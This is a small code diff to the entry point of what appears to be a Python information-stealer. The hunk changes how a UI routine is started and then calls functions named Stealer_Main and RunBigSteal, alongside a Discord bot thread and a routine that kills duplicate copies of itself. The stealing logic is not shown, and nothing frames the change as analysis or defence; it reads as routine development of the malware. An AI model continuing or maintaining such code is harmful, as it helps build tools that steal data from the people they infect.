@@ -529,7 +529,7 @@ def start_discord_bot():
 
 if __name__ == "__main__":
     threading.Thread(target=start_discord_bot, daemon=True).start()
-    threading.Thread(target=RunMainUI, daemon=True).start()
+    RunMainUI()
     Stealer_Main()
     RunBigSteal()
     kill_duplicates_of_self()
